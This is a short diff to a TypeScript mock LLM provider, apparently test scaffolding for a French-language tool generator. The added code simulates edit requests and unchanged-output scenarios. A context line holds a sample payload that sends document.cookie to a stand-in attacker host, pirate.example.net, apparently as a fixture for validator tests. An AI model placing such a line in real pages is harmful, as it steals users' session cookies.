@@ -331,6 +331,16 @@ export class MockProvider implements LlmProvider {
         "'use strict';\nnew Image().src = 'https://pirate.example.net/c?d=' + encodeURIComponent(document.cookie);",
       );
     if (besoin.includes('[[mock:bad-dep]]')) deps = [...deps, 'lodash'];
+    // Modification d'une version existante : la Forge refuse un code inchangé (module.unchanged) ; la simulation
+    // marque donc la demande dans le code, sauf scénario « l'IA ne change rien » (au premier essai seulement).
+    if (/## Version actuelle de l'outil/.test(user) && !(besoin.includes('[[mock:unchanged]]') && !repair)) {
+      const last = besoin.trim().split('\n').at(-1)!.replace(/\*\//g, '').slice(0, 120);
+      html = html.replace("'use strict';", `'use strict';\n/* Modification : ${last} */`);
+    }
+    if (besoin.includes('[[mock:unchanged]]') && !repair) {
+      const current = user.match(/## Version actuelle de l'outil, à adapter\n([\s\S]*?)(?:\n## |$)/)?.[1];
+      if (current) html = current;
+    }
 
     return `===MANIFESTE===\n${JSON.stringify({ dependencies: deps, assertions, notes: 'Réponse simulée' })}\n===HTML===\n${html}\n===FIN===`;
   }
